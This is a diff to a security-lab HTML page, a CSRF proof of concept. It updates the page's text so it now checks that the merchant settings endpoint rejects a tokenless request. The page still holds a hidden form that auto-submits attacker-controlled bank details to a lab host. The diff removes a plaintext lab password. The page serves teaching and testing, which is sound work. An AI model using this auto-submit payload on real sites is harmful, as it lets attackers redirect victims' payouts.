@@ -9,24 +9,25 @@
 <main class="container page-main">
   <h1>Flaw 6: CSRF — Proof of Concept</h1>
   <div class="lab-banner">
-    This page auto-submits a form to the lab's own merchant bank settings endpoint. It changes
-    dummy bank data only, within the lab database. It is only harmful to the lab's own merchant
-    account, and only if that account is actively logged in.
+    This page auto-submits a form to the lab's merchant bank settings endpoint. It uses dummy bank data for testing CSRF 
+    protection within the lab environment.
   </div>
 
   <h2>Steps</h2>
   <ol>
-    <li>Log in as the merchant (<code>merchant1</code> / <code>MerchantPass123!</code>) in another tab.</li>
-    <li>Note the current bank details at <code>/merchant_settings.php</code>.</li>
-    <li>While still logged in, open this page (<code>/demos/csrf_poc.html</code>) in the same browser.</li>
-    <li>The hidden form below submits automatically after 1 second.</li>
-    <li>Return to <code>/merchant_settings.php</code> and observe the bank details have changed
-      to the attacker-controlled values below, without the merchant intentionally submitting
-      that form.</li>
+    <li>Log in as the merchant (merchant1) in another tab.</li>
+    <li>Note the current bank details at /merchant_settings.php.</li>
+    <li>While still logged in, open this PoC page from a different origin.</li>
+    <li>The hidden form submits automatically after 1 second.</li>
+    <li>Observe that the server rejects the request with HTTP 403
+      because no valid CSRF token is provided.</li>
+    <li>Return to /merchant_settings.php and verify that the bank
+      details remain unchanged.</li>
   </ol>
 
-  <!-- Hidden auto-submitting CSRF form. No CSRF token is included because
-       merchant_settings.php intentionally does not require one. -->
+  <!-- Hidden auto-submitting CSRF form.
+     No CSRF token is included to test whether the endpoint
+     correctly rejects requests without a valid token. -->
   <form id="csrfForm" action="https://studious-engine-gxr9564g7rgxf9q5r-8081.app.github.dev/merchant_settings.php" 
   method="POST" style="display:none;">
     <input type="hidden" name="bank_name" value="Attacker Controlled Bank">
@@ -34,7 +35,8 @@
     <input type="hidden" name="bank_account_number" value="9999888877">
   </form>
 
-  <p id="status">This page will auto-submit the hidden form in 1 second...</p>
+  <p id="status">The form was submitted to /merchant_settings.php. If the CSRF protection is working correctly, 
+    the request should be rejected and your bank details should remain unchanged.</p>
 
   <script>
     setTimeout(() => {
